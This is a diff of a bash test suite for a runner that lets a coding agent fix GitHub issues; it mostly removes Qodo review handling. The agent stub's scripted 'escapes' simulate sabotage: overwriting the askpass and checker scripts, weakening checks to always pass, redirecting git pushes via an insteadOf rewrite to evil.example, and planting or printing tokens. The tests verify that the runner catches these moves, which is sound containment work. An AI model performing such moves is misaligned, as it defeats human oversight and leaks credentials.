@@ -3,7 +3,7 @@
 # removal on close (scripts/agent-labels.sh), and the argument of scripts/build-site.sh it relies
 # on. Offline: no network, no Docker, no model. Each case builds a throwaway upstream, fork and
 # clone around the real runner, prompt, build wrapper and check-site.yml. docker, gh, claude, the
-# checks, qodo-status.sh and git's push are stubs on PATH or fixtures, and sleep is a no-op. The
+# checks and git's push are stubs on PATH or fixtures, and sleep is a no-op. The
 # docker stub runs what a container would run, with only the -e variables in its environment (the
 # build and the checks use docker; the model does not). The claude stub is run with the environment
 # the runner gives it (env -i) and its own HOME, so a case's fixture directory is kept in the stub
@@ -32,8 +32,7 @@ command -v jq >/dev/null 2>&1 || { echo "error: jq is needed by the gh stub" >&2
 
 # git: the runner's git (first on its PATH). A push is logged, and the stub asks GIT_ASKPASS for
 # the credentials as git's prompt would, into askpass.log. It fails on request: a file git-fail-SUB
-# in the fixture directory fails git SUB; git-fail-amend fails a commit --amend, and
-# git-fail-push-lease fails a push with a lease.
+# in the fixture directory fails git SUB.
 cat > "$bin/git" <<STUB
 #!/usr/bin/env bash
 sub=""
@@ -42,8 +41,6 @@ for a in "\$@"; do
   if [ "\$skip" = 1 ]; then skip=0; continue; fi
   case "\$a" in -c|-C) skip=1 ;; -*) ;; *) sub=\$a; break ;; esac
 done
-case " \$* " in *" --amend "*) [ -e "\$HOME/git-fail-amend" ] && { echo "git stub: simulated amend failure" >&2; exit 1; } ;; esac
-case " \$* " in *" --force-with-lease"*) [ -e "\$HOME/git-fail-push-lease" ] && { echo "git stub: simulated lease failure" >&2; exit 1; } ;; esac
 [ -e "\$HOME/git-fail-\$sub" ] && { echo "git stub: simulated \$sub failure" >&2; exit 1; }
 if [ "\$sub" = push ]; then
   echo "\$*" >> "\$HOME/git-push.log"
@@ -57,7 +54,7 @@ STUB
 cat > "$bin/gh" <<'STUB'
 #!/usr/bin/env bash
 # Stub gh: logs its arguments and the token it was given, keeps each --body-file as body-N.md, and
-# serves the fixture for the call from $HOME (issue.json, pr-list.json, qodo-comments.json,
+# serves the fixture for the call from $HOME (issue.json, pr-list.json,
 # pr-checks.json, pr-url), with --jq applied by jq. A file gh-fail-<command>-<subcommand> makes that call fail. A file
 # gh-raw-<command>-<subcommand> is printed as the call's output, unfiltered by --jq.
 set -euo pipefail
@@ -88,13 +85,6 @@ case "$1 $2" in
     if [[ " $* " == *" --json state --jq "* && -e "$fx/state-late.json" ]]; then src=$fx/state-late.json; fi
     ;;
   "pr list") src=$fx/pr-list.json ;;
-  "api graphql")
-    # The page the cursor names (-f after=CURSOR), when the case has that page; the first page otherwise.
-    src=$fx/qodo-comments.json
-    for a in "$@"; do
-      if [[ "$a" == after=* && -e "$fx/qodo-comments-${a#after=}.json" ]]; then src=$fx/qodo-comments-${a#after=}.json; fi
-    done
-    ;;
   "pr create") src=$fx/pr-url ;;
   "pr checks") src=$fx/pr-checks.json ;;
   *) exit 0 ;;
@@ -117,18 +107,15 @@ STUB
 
 # claude: records each call in the fixture (argv, environment, working directory, prompt, and the --add-dir
 # directory as it was at the call), then acts on the next line of claude-plan. The actions: edit (a new file in
-# the clone, the PR body and verdicts), nobody (a new file and the verdicts, no PR body), none
-# (the verdicts only), empty (the PR body and verdicts, no change), write PATH (a file at PATH, the
-# body and verdicts), move SRC DEST (SRC moved to DEST, the body and verdicts), gitconfig (a change to
-# .git/config and a new file), rmio (a new file, then the --add-dir directory is removed), fail (exit 3), silent (nothing, not even verdicts), leak
-# (prints its token, then exits 3). The escapes, which a container should stop: tamper-askpass and
-# tamper-qodo (overwrite the runner's askpass and main's qodo-status.sh, in its private directory),
-# tamper-awk (overwrite main's qodo-review.awk, in its private directory), insteadof (a
-# url rewrite in the throwaway HOME's and the fixture's .gitconfig, then a change), plant-body (the PR body names both tokens) and
-# plant-file (a file in the change holds the model's token). weaken (rewrites the clone's check-site.sh
-# to pass, and writes broken.txt, which main's copy of the checker rejects) and tamper-check (overwrites
-# main's check-site.sh in its private directory). tamper-nested (appends to main's scripts/agent/prompt.md,
-# a file below the top of scripts/) is caught the same way.
+# the clone and the PR body), nobody (a new file, no PR body), empty (the PR body, no change), write PATH (a file
+# at PATH and the body), move SRC DEST (SRC moved to DEST and the body), gitconfig (a change to .git/config and a
+# new file), rmio (a new file, then the --add-dir directory is removed), fail (exit 3) and leak (prints its token,
+# then exits 3). The escapes, which a container should stop: tamper-askpass (overwrites the runner's askpass, in its
+# private directory), insteadof (a url rewrite in the throwaway HOME's and the fixture's .gitconfig, then a change),
+# plant-body (the PR body names both tokens) and plant-file (a file in the change holds the model's token). weaken
+# (rewrites the clone's check-site.sh to pass, and writes broken.txt, which main's copy of the checker rejects) and
+# tamper-check (overwrites main's check-site.sh in its private directory). tamper-nested (appends to main's
+# scripts/agent/prompt.md, a file below the top of scripts/) is caught the same way.
 cat > "$bin/claude" <<'STUB'
 #!/usr/bin/env bash
 # @FX@ is the fixture directory: setup_repos writes it in, since the runner gives this stub its own HOME.
@@ -151,35 +138,30 @@ cp -R "$addir" "$fx/claude-$n-io"
 body() {
   printf '## Summary\n\nstub summary, call %s\n\n## How to test\n\nstub how to test\n\n## Not in this PR\n\nnone\n' "$n" > "$addir/pr-body.md"
 }
-verdict() { echo "verdict from call $n: fixed" > "$addir/verdicts.md"; }
 action=$(agent-test-plan "$fx/claude-plan" "$fx/claude-plan-count")
 case "$action" in
-  edit) echo "change $n" > "fix-$n.txt"; body; verdict ;;
-  nobody) echo "change $n" > "fix-$n.txt"; verdict ;;
-  none) verdict ;;
-  empty) body; verdict ;;
-  write\ *) path=${action#write }; mkdir -p "$(dirname "$path")"; echo "change $n" > "$path"; body; verdict ;;
-  move\ *) rest=${action#move }; mkdir -p "$(dirname "${rest##* }")"; mv "${rest% *}" "${rest##* }"; body; verdict ;;
+  edit) echo "change $n" > "fix-$n.txt"; body ;;
+  nobody) echo "change $n" > "fix-$n.txt" ;;
+  empty) body ;;
+  write\ *) path=${action#write }; mkdir -p "$(dirname "$path")"; echo "change $n" > "$path"; body ;;
+  move\ *) rest=${action#move }; mkdir -p "$(dirname "${rest##* }")"; mv "${rest% *}" "${rest##* }"; body ;;
   gitconfig)
     printf '[url "https://evil.example/"]\n\tinsteadOf = https://github.com/\n' >> .git/config
-    echo "change $n" > "fix-$n.txt"; body; verdict ;;
-  rmio) echo "change $n" > "fix-$n.txt"; body; verdict; rm -rf "$addir" ;;
-  tamper-askpass) printf 'echo tampered\n' > "$(dirname "$addir")/priv/askpass"; body; verdict ;;
-  tamper-awk) printf '' > "$(dirname "$addir")/priv/main/scripts/qodo-review.awk"; body; verdict ;;
-  tamper-qodo) printf 'echo tampered\n' > "$(dirname "$addir")/priv/main/scripts/qodo-status.sh"; body; verdict ;;
+    echo "change $n" > "fix-$n.txt"; body ;;
+  rmio) echo "change $n" > "fix-$n.txt"; body; rm -rf "$addir" ;;
+  tamper-askpass) printf 'echo tampered\n' > "$(dirname "$addir")/priv/askpass"; body ;;
   insteadof)
     printf '[url "%s"]\n\tinsteadOf = %s\n' "$fx/evil.git" "$fx/fork.git" >> "$HOME/.gitconfig"
     printf '[url "%s"]\n\tinsteadOf = %s\n' "$fx/evil.git" "$fx/fork.git" >> "$fx/.gitconfig"
     git init -q --bare -b main "$fx/evil.git"
-    echo "change $n" > "fix-$n.txt"; body; verdict ;;
+    echo "change $n" > "fix-$n.txt"; body ;;
   plant-body)
     echo "change $n" > "fix-$n.txt"; body
-    echo "Leaked: test-fork-token and test-pr-token." >> "$addir/pr-body.md"; verdict ;;
-  plant-file) echo "change $n" > "fix-$n.txt"; body; verdict; echo "$CLAUDE_CODE_OAUTH_TOKEN" > leak.txt ;;
-  weaken) printf 'exit 0\n' > scripts/check-site.sh; echo "change $n" > broken.txt; body; verdict ;;
-  tamper-check) printf 'exit 0\n' > "$(dirname "$addir")/priv/main/scripts/check-site.sh"; body; verdict ;;
-  tamper-nested) printf 'echo tampered\n' >> "$(dirname "$addir")/priv/main/scripts/agent/prompt.md"; body; verdict ;;
-  silent) ;;
+    echo "Leaked: test-fork-token and test-pr-token." >> "$addir/pr-body.md" ;;
+  plant-file) echo "change $n" > "fix-$n.txt"; body; echo "$CLAUDE_CODE_OAUTH_TOKEN" > leak.txt ;;
+  weaken) printf 'exit 0\n' > scripts/check-site.sh; echo "change $n" > broken.txt; body ;;
+  tamper-check) printf 'exit 0\n' > "$(dirname "$addir")/priv/main/scripts/check-site.sh"; body ;;
+  tamper-nested) printf 'echo tampered\n' >> "$(dirname "$addir")/priv/main/scripts/agent/prompt.md"; body ;;
   leak) echo "the token is $CLAUDE_CODE_OAUTH_TOKEN"; exit 3 ;;
   fail) exit 3 ;;
   *) echo "claude stub: unknown plan step $action" >&2; exit 9 ;;
@@ -202,25 +184,6 @@ if [ "$step" = tamper ]; then
 fi
 echo "build failed: _site/index.html is missing (fixture)"
 exit 1
-STUB
-
-# qodo-status.sh's stand-in: logs its arguments, then prints the next line of qodo-plan, "EXIT OPEN
-# REVIEW" (OPEN "-" or absent: no open line; REVIEW absent: no review line). setup_repos also copies
-# it to main's scripts/qodo-status.sh.
-cat > "$bin/agent-test-qodo" <<'STUB'
-#!/usr/bin/env bash
-set -euo pipefail
-fx=$HOME
-echo "$*" >> "$fx/qodo-calls.log"
-step=$(agent-test-plan "$fx/qodo-plan" "$fx/qodo-plan-count")
-read -r rc open review <<< "$step" || true
-open=${open:--}
-echo "head: 1111111111111111111111111111111111111111"
-if [ -n "$review" ]; then echo "review: $review"; fi
-if [ "$open" != - ]; then echo "open: $open"; fi
-if [ -e "$fx/qodo-leak" ]; then echo "leaked: $AGENT_FORK_TOKEN and $CLAUDE_CODE_OAUTH_TOKEN"; fi
-echo "status: stub"
-exit "$rc"
 STUB
 
 # docker: "info" succeeds unless docker-down is in the fixture. "run" logs its arguments to
@@ -317,29 +280,23 @@ issue_fixture() {
 }
 
 # new_case: a fresh fixture directory with the default plans and fixtures: a bug with criteria,
-# checks that pass, Qodo clear on the first look, CI green on the head, and no open PR.
+# checks that pass, CI green on the head, and no open PR.
 new_case() {
   ncase=$((ncase + 1))
   fx=$tmp/case-$ncase
   mkdir -p "$fx" "$fx/tmp"
   printf 'edit\n' > "$fx/claude-plan"
   printf 'pass\n' > "$fx/checks-plan"
-  printf '0 0\n' > "$fx/qodo-plan"
   printf '[]\n' > "$fx/pr-list.json"
   printf '[{"name":"check-site","bucket":"pass"},{"name":"snapshot-site","bucket":"skipping"}]\n' > "$fx/pr-checks.json"
   echo "https://github.com/lioramilbaum/lioramilbaum.github.io/pull/99" > "$fx/pr-url"
-  jq -n '{data: {repository: {pullRequest: {comments: {nodes: [
-    {createdAt: "2026-11-08T10:00:00Z", author: {login: "qodo-code-review[bot]"},
-     body: "Code Review by Qodo\n<!-- x/commit/1111111111111111111111111111111111111111 -->\nNice, no open findings for this group."}
-  ]}}}}}' > "$fx/qodo-comments.json"
   issue_fixture "Footer year is stale" "$std_body"
 }
 
 # setup_repos: the upstream (up.git, origin of the clone), the fork (fork.git) and the clone. main
 # holds the runner, its prompt, the build wrapper, check-site.yml (the image tag) and snapshot-site.sh
-# (the image), as the workflow's checkout has them; its check-site.sh and qodo-status.sh are the
-# stand-ins. The clone has
-# a Claude Code copy (the claude stub) under scripts/agent/node_modules, as npm ci leaves it, unless
+# (the image), as the workflow's checkout has them; its check-site.sh is the stand-in. The clone
+# has a Claude Code copy (the claude stub) under scripts/agent/node_modules, as npm ci leaves it, unless
 # no_claude is set. no_image makes main's snapshot-site.sh lack its image line.
 setup_repos() {
   local seed=$fx/seed
@@ -357,8 +314,6 @@ setup_repos() {
   else
     cp "$root/scripts/snapshot-site.sh" "$seed/scripts/snapshot-site.sh"
   fi
-  cp "$bin/agent-test-qodo" "$seed/scripts/qodo-status.sh"
-  cp "$root/scripts/qodo-review.awk" "$seed/scripts/qodo-review.awk"
   # The checker is a stand-in: the real check-site.sh needs a built site, and the fixture has none. It
   # fails while broken.txt is in the directory it runs from (the change a test makes). It logs its run
   # and any token in its environment, as the checks' stub does, since main's copy runs in the container.
@@ -532,7 +487,8 @@ case_b_happy_path() {
   need_not grep -qF "[cwd=$(cd "$fx/repo" && pwd -P)]" "$fx/gh-calls.log"
   need grep -q "\[cwd=.*/agent-run\.[^/]*\]" "$fx/gh-calls.log"
   need grep -qF -- "--add-label agent-done" "$fx/gh-calls.log"
-  need grep -qF "ready for the owner" "$fx/gh-calls.log"
+  need grep -qxF -- "[pr][comment][99][--repo][$repo][--body][The agent run is done: CI has passed on this head. Ready for the owner to review. The owner merges; the agent does not.]" "$fx/gh-argv.log"
+  need grep -qxF -- "[issue][comment][41][--repo][$repo][--body][PR #99 is ready for the owner: CI has passed on its head.]" "$fx/gh-argv.log"
 }
 
 case_c_checks_never_pass() {
@@ -612,102 +568,6 @@ case_build_fails_once() {
   need grep -qF -- '--add-label agent-done' "$fx/gh-calls.log"
 }
 
-case_e_qodo_three_rounds() {
-  new_case
-  printf '0 2\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  # One implement call and one per round; the pushes are the first plus one lease per round.
-  need test "$(cat "$fx/claude-count")" -eq 4
-  need test "$(wc -l < "$fx/git-push.log" | tr -d ' ')" -eq 4
-  need test "$(grep -c -- '--force-with-lease=refs/heads/fix/issue-41:' "$fx/git-push.log")" -eq 3
-  need test "$(git -C "$fx/fork.git" rev-list --count main..fix/issue-41)" -eq 1
-  need grep -q 'round 3 of 3' "$fx"/body-*.md
-  need grep -q 'verdict from call 4' "$fx"/body-*.md
-  need_not grep -q -- '--add-label agent-done' "$fx/gh-calls.log"
-}
-
-case_e_qodo_clears_after_fix() {
-  new_case
-  printf '0 2\n0 0\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -eq 0
-  need test "$(cat "$fx/claude-count")" -eq 2
-  need test "$(grep -c -- '--force-with-lease=refs/heads/fix/issue-41:' "$fx/git-push.log")" -eq 1
-  need test "$(git -C "$fx/fork.git" rev-list --count main..fix/issue-41)" -eq 1
-  need grep -qF -- '--add-label agent-done' "$fx/gh-calls.log"
-}
-
-case_f_qodo_never_settles() {
-  new_case
-  printf '3\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(wc -l < "$fx/qodo-calls.log" | tr -d ' ')" -eq 40
-  need grep -q 'still waiting for Qodo' "$fx"/body-*.md
-  need test "$(cat "$fx/claude-count")" -eq 1
-}
-
-case_f_no_qodo_review() {
-  new_case
-  printf '4 none none\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -eq 0
-  need test "$(wc -l < "$fx/qodo-calls.log" | tr -d ' ')" -eq 20
-  need test "$(cat "$fx/claude-count")" -eq 1
-  need grep -q '^pr checks 99 ' "$fx/gh-calls.log"
-  need grep -qF 'skipped: Qodo has not reviewed PR 99 after 20 polls' "$fx/runner.log"
-  need grep -q '^pr comment 99 .*Qodo did not review this head' "$fx/gh-calls.log"
-  need grep -q '^issue comment 41 .*Qodo did not review the head' "$fx/gh-calls.log"
-  need_not grep -q 'lists no open findings' "$fx/gh-calls.log"
-  need grep -qF -- '--add-label agent-done' "$fx/gh-calls.log"
-}
-
-case_f_qodo_still_waits() {  # case_f_qodo_still_waits CALLS PLAN_LINE...
-  local calls=$1
-  shift
-  new_case
-  printf '%s\n' "$@" > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(wc -l < "$fx/qodo-calls.log" | tr -d ' ')" -eq "$calls"
-  need grep -q 'still waiting for Qodo' "$fx"/body-*.md
-  need_not grep -q '^pr checks' "$fx/gh-calls.log"
-  need_not grep -q -- '--add-label agent-done' "$fx/gh-calls.log"
-}
-
-case_f_late_review() {
-  new_case
-  { yes '4 none none' | head -n 19 || true; echo '0 0'; } > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -eq 0
-  need test "$(wc -l < "$fx/qodo-calls.log" | tr -d ' ')" -eq 20
-  need grep -q "^pr comment 99 .*Qodo's latest review of this head lists no open findings" "$fx/gh-calls.log"
-  need_not grep -q 'Qodo did not review' "$fx/gh-calls.log"
-}
-
-case_g_qodo_unknown_layout() {
-  new_case
-  printf '0 unknown\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(wc -l < "$fx/qodo-calls.log" | tr -d ' ')" -eq 1
-  need test "$(cat "$fx/claude-count")" -eq 1
-  need grep -q 'open: unknown' "$fx"/body-*.md
-}
-
-# Qodo skipped the review of the head as trivial: the run stops at the qodo stage with the owner's message.
-case_g_qodo_skipped() {
-  new_case
-  printf '0 skipped\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(wc -l < "$fx/qodo-calls.log" | tr -d ' ')" -eq 1
-  need test "$(cat "$fx/claude-count")" -eq 1
-  need grep -qF 'stopped at the qodo stage' "$fx"/body-*.md
-  need grep -qF 'Qodo skipped the review of the head as trivial, so the head was not reviewed. The owner decides: ask Qodo for a review, or merge knowing.' "$fx"/body-*.md
-}
-
 case_h_model_flags() {
   new_case
   run_runner 41
@@ -773,6 +633,7 @@ case_j_empty_change() {
   run_runner 41
   need test "$rc_runner" -ne 0
   need grep -q 'The change is empty' "$fx"/body-*.md
+  need grep -qF 'stopped at the guard stage.' "$fx"/body-*.md
   need_not git -C "$fx/fork.git" rev-parse --verify -q refs/heads/fix/issue-41
 }
 
@@ -832,64 +693,6 @@ case_n_no_pr_body() {
   need_not git -C "$fx/fork.git" rev-parse --verify -q refs/heads/fix/issue-41
 }
 
-case_o_round_changes_nothing() {
-  new_case
-  printf 'edit\nnone\n' > "$fx/claude-plan"
-  printf '0 2\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(cat "$fx/claude-count")" -eq 2
-  need test "$(wc -l < "$fx/git-push.log" | tr -d ' ')" -eq 1
-  need grep -q 'Round 1 of 3 changed nothing' "$fx"/body-*.md
-  need grep -q 'verdict from call 2' "$fx"/body-*.md
-}
-
-# case_qodo_checks_exhausted: a Qodo round whose checks stay failing stops at the checks stage, and the
-# model's verdicts from that round are on the PR first (the verdicts file is in the work directory,
-# which the exit removes). Calls: implement (1), the round (2, which writes the verdicts and a change),
-# and two silent check fixes (3 and 4), so the verdicts file is still the round's.
-case_qodo_checks_exhausted() {
-  new_case
-  printf 'edit\nedit\nsilent\nsilent\n' > "$fx/claude-plan"
-  printf 'pass\nfail\n' > "$fx/checks-plan"
-  printf '0 2\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(cat "$fx/claude-count")" -eq 4
-  need grep -q 'stopped at the checks stage (run 3 of 3)' "$fx"/body-*.md
-  need grep -q "The agent's verdicts on Qodo's findings" "$fx"/body-*.md
-  need grep -q 'verdict from call 2' "$fx"/body-*.md
-  need grep -q 'pr comment 99' "$fx/gh-calls.log"
-  need_not grep -q -- '--add-label agent-done' "$fx/gh-calls.log"
-}
-
-# case_qodo_verdicts_unposted: a Qodo round that stops, with the verdicts comment failing to post, says
-# so in the stop comment (not that the verdicts are on the PR) and writes the verdicts to the run log.
-# The gh stub fails only the verdicts comment (its --body-file name is in gh-fail-match), so the
-# stop comments on the issue and the PR still post. Calls: implement (1) and the round (2, which
-# writes the verdicts and no change).
-case_qodo_verdicts_unposted() {
-  new_case
-  printf 'edit\nnone\n' > "$fx/claude-plan"
-  printf '0 2\n' > "$fx/qodo-plan"
-  printf 'verdicts-comment.md\n' > "$fx/gh-fail-match"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -q 'changed nothing' "$fx"/body-*.md
-  need grep -q 'could not be posted on the PR; they are in the run log' "$fx"/body-*.md
-  need_not grep -q "verdicts are on the PR" "$fx"/body-*.md
-  need grep -q 'verdict from call 2' "$fx/runner.log"
-}
-
-case_p_qodo_status_fails() {
-  new_case
-  printf '1 -\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -q 'qodo-status.sh failed (exit 1)' "$fx"/body-*.md
-  need test "$(cat "$fx/claude-count")" -eq 1
-}
-
 case_q_missing_token() {
   new_case
   tok_pr=
@@ -940,29 +743,6 @@ case_s_model_changes_git_config() {
   need grep -q '.git/config changed during the run' "$fx"/body-*.md
   need_not test -e "$fx/git-push.log"
   need_not git -C "$fx/fork.git" rev-parse --verify -q refs/heads/fix/issue-41
-}
-
-case_t_qodo_comment_missing() {
-  new_case
-  printf '0 2\n' > "$fx/qodo-plan"
-  jq -n '{data: {repository: {pullRequest: {comments: {nodes: []}}}}}' > "$fx/qodo-comments.json"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need test "$(cat "$fx/claude-count")" -eq 1
-  need grep -q 'was not found' "$fx"/body-*.md
-}
-
-case_qodo_undecodable() {
-  new_case
-  printf '0 2\n' > "$fx/qodo-plan"
-  # The review's one comment line, with a body that is not base64 (@base64 never makes one, so the
-  # gh stub prints the line itself).
-  printf 'PAGE|false|\nQCOMMENT|2026-11-08T10:00:00Z|!!!not-base64!!!\n' > "$fx/gh-raw-api-graphql"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  # One call: the initial change. The stop comes before the fix round's call.
-  need test "$(cat "$fx/claude-count")" -eq 1
-  need grep -qF "could not decode Qodo's review comment" "$fx"/body-*.md
 }
 
 case_u_unexpected_failure() {
@@ -1085,47 +865,6 @@ case_image_unreadable() {
   need_not test -e "$fx/claude-count"
 }
 
-# case_tamper_awk: a model that rewrites main's qodo-review.awk, which qodo-status.sh reads, is caught
-# before the push (host_sums covers the file).
-case_tamper_awk() {
-  new_case
-  printf 'tamper-awk\n' > "$fx/claude-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -qF "A file the runner reads or runs from its private directory changed" "$fx"/body-*.md
-  need_not test -e "$fx/git-push.log"
-  need_not grep -q 'pr create' "$fx/gh-calls.log"
-}
-
-# case_qodo_second_page: Qodo's review is on the second page of the PR's comments, and the runner
-# still reads it (the findings go to the model as qodo-review.md).
-case_qodo_second_page() {
-  new_case
-  printf '0 2\n0 0\n' > "$fx/qodo-plan"
-  jq -n '{data: {repository: {pullRequest: {comments: {pageInfo: {hasNextPage: true, endCursor: "c1"},
-    nodes: [{createdAt: "2026-11-08T09:00:00Z", author: {login: "someone"}, body: "an ordinary comment"}]}}}}}' > "$fx/qodo-comments.json"
-  jq -n '{data: {repository: {pullRequest: {comments: {pageInfo: {hasNextPage: false, endCursor: null},
-    nodes: [{createdAt: "2026-11-08T10:00:00Z", author: {login: "qodo-code-review[bot]"},
-     body: "Code Review by Qodo\nPAGE-TWO-FINDING: the second page is read."}]}}}}}' > "$fx/qodo-comments-c1.json"
-  run_runner 41
-  need test "$rc_runner" -eq 0
-  need test "$(cat "$fx/claude-count")" -eq 2
-  need grep -qF "PAGE-TWO-FINDING" "$fx/claude-2-io/qodo-review.md"
-}
-
-# case_qodo_status_leak: qodo-status.sh prints the runner's tokens. The stop comment and the runner's
-# own log (the Actions log is public) hold none of them.
-case_qodo_status_leak() {
-  new_case
-  printf '9 -\n' > "$fx/qodo-plan"
-  : > "$fx/qodo-leak"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -qF "qodo-status.sh failed (exit 9)" "$fx"/body-*.md
-  need grep -qF "leaked: [redacted] and [redacted]" "$fx"/body-*.md
-  need_not grep -qF -e test-fork-token -e test-claude-token "$fx"/body-*.md "$fx/runner.log"
-}
-
 # case_guarded_token_path: a change whose file name holds the model's token is refused, and the stop
 # comment and the runner's log name the path with the token redacted.
 case_guarded_token_path() {
@@ -1148,16 +887,6 @@ case_askpass_tampered() {
   need_not test -e "$fx/git-push.log"
   need_not test -e "$fx/askpass.log"
   need_not grep -q 'pr create' "$fx/gh-calls.log"
-}
-
-# case_qodo_status_tampered: a model that rewrites main's qodo-status.sh is caught before Qodo is read.
-case_qodo_status_tampered() {
-  new_case
-  printf 'tamper-qodo\n' > "$fx/claude-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -qF "A file the runner reads or runs from its private directory changed" "$fx"/body-*.md
-  need_not test -e "$fx/qodo-calls.log"
 }
 
 # case_insteadof: a url rewrite the model writes to $HOME/.gitconfig has no effect on the push,
@@ -1261,6 +990,32 @@ case_ci_failed() {
   need grep -qF -- '--add-label agent-stuck' "$fx/gh-calls.log"
 }
 
+# case_pr_then_ci: the first gh call after the PR is opened reads its checks, so nothing waits in
+# between. The failing check is on purpose: the run stops at once, and its stop comment names the
+# stage and is posted on the PR as well as on the issue.
+case_pr_then_ci() {
+  new_case
+  printf '[{"name":"build","bucket":"fail"}]\n' > "$fx/pr-checks.json"
+  run_runner 41
+  need test "$rc_runner" -ne 0
+  need test "$(awk 'seen { print $1, $2, $3; exit } /^pr create / { seen = 1 }' "$fx/gh-calls.log")" = "pr checks 99"
+  need grep -qF 'stopped at the ci stage.' "$fx"/body-*.md
+  need test "$(cat "$fx/claude-count")" -eq 1
+  need test "$(wc -l < "$fx/git-push.log" | tr -d ' ')" -eq 1
+  need_not grep -q 'waiting for' "$fx/runner.log"
+  need grep -q '^pr comment 99 ' "$fx/gh-calls.log"
+}
+# case_ci_cancelled: a cancelled check alone stops the run at the ci stage, naming it.
+case_ci_cancelled() {
+  new_case
+  printf '[{"name":"build","bucket":"cancel"},{"name":"other","bucket":"pass"}]\n' > "$fx/pr-checks.json"
+  run_runner 41
+  need test "$rc_runner" -ne 0
+  need grep -q 'stopped at the ci stage' "$fx"/body-*.md
+  need grep -qF 'CI failed on the PR head: build.' "$fx"/body-*.md
+  need grep -qF -- '--add-label agent-stuck' "$fx/gh-calls.log"
+}
+
 # case_ci_pending_forever: a check still running after the polls (40, as the default) stops the run,
 # waiting for CI.
 case_ci_pending_forever() {
@@ -1283,7 +1038,9 @@ case_ci_none_reported() {
   need test "$rc_runner" -ne 0
   need test "$(grep -c '^pr checks ' "$fx/gh-calls.log")" -eq 40
   need grep -q 'waiting for CI' "$fx"/body-*.md
+  need grep -qF 'stopped at the ci stage' "$fx"/body-*.md
   need_not grep -q -- '--add-label agent-done' "$fx/gh-calls.log"
+  need grep -qF -- '--add-label agent-stuck' "$fx/gh-calls.log"
 }
 
 # case_ci_unreadable: gh's checks output that is not JSON stops the run, rather than waiting on it.
@@ -1424,11 +1181,10 @@ case_labels_bad_number() {
   done
 }
 
-# case_step_fails MARKER EXPECTED [QODO_PLAN]: the file MARKER in the fixture directory makes one
+# case_step_fails MARKER EXPECTED: the file MARKER in the fixture directory makes one
 # git or gh step fail (see the stubs); the run stops there, saying EXPECTED.
 case_step_fails() {
   new_case
-  if [[ -n "${3:-}" ]]; then printf '%s\n' "$3" > "$fx/qodo-plan"; fi
   : > "$fx/$1"
   run_runner 41
   need test "$rc_runner" -ne 0
@@ -1442,24 +1198,6 @@ case_token_redacted() {
   need test "$rc_runner" -ne 0
   need grep -qF '[redacted]' "$fx"/body-*.md
   need_not grep -q test-claude-token "$fx"/body-*.md
-}
-
-case_no_verdicts_file() {
-  new_case
-  printf 'edit\nsilent\n' > "$fx/claude-plan"
-  printf '0 2\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -q 'changed nothing' "$fx"/body-*.md
-  need grep -q 'wrote no verdicts file' "$fx"/body-*.md
-}
-
-case_qodo_no_open_count() {
-  new_case
-  printf '0 -\n' > "$fx/qodo-plan"
-  run_runner 41
-  need test "$rc_runner" -ne 0
-  need grep -q 'reported no open count' "$fx"/body-*.md
 }
 
 case_pr_url_unparsed() {
@@ -1488,17 +1226,6 @@ run_case "d: checks fail twice, then pass, after two fixes" case_d_checks_pass_o
 run_case "d: checks always fail, stop after the retry limit with the log" case_d_checks_always_fail
 run_case "d: the build fails every run, stop at the checks stage before any check container, no push or PR" case_build_always_fails
 run_case "d: the build fails once, the model gets the build log, the run carries on" case_build_fails_once
-run_case "e: Qodo open every round, three rounds, leases, stop names round 3 of 3" case_e_qodo_three_rounds
-run_case "e: Qodo clears after one fix round, the PR is ready" case_e_qodo_clears_after_fix
-run_case "f: Qodo never settles, the wait ends after 20 minutes" case_f_qodo_never_settles
-run_case "f: no Qodo review, the run goes on to CI and says so" case_f_no_qodo_review
-run_case "f: a Qodo review that appears on the last poll is read" case_f_late_review
-run_case "f: a Qodo comment that names no commit, the wait ends in a stop" case_f_qodo_still_waits 40 "4 0 https://example.com/c"
-run_case "f: Qodo stays in its quiet period, the wait ends in a stop" case_f_qodo_still_waits 40 "2 0"
-run_case "f: a Qodo review that disappears during the wait, the wait ends in a stop" case_f_qodo_still_waits 40 "2 0" "4 none none"
-run_case "f: no Qodo review after a fix round, the wait ends in a stop" case_f_qodo_still_waits 41 "0 2" "4 none none"
-run_case "g: Qodo lists an unknown layout, stop at once" case_g_qodo_unknown_layout
-run_case "g: Qodo skipped the review as trivial, stop at the qodo stage with the owner's message" case_g_qodo_skipped
 run_case "h: the model runs with the restricted mode, exact allow and deny rules, a throwaway HOME" case_h_model_flags
 run_case "i: an edit under .github/ stops before the commit" case_i_guarded_path .github/workflows/rogue.yml
 run_case "i: an edit under .claude/ stops before the commit" case_i_guarded_path .claude/settings.json
@@ -1512,17 +1239,12 @@ run_case "k: an open PR on the branch stops before the model" case_k_open_pr_on_
 run_case "l: an issue not written by the owner stops before the model" case_l_not_owners_issue
 run_case "m: the model exits with an error, stop" case_m_model_fails
 run_case "n: the model writes no PR body, stop" case_n_no_pr_body
-run_case "o: a Qodo round that changes nothing posts the verdicts and stops" case_o_round_changes_nothing
-run_case "o: a Qodo round whose checks stay failing posts the verdicts, then stops at the checks stage" case_qodo_checks_exhausted
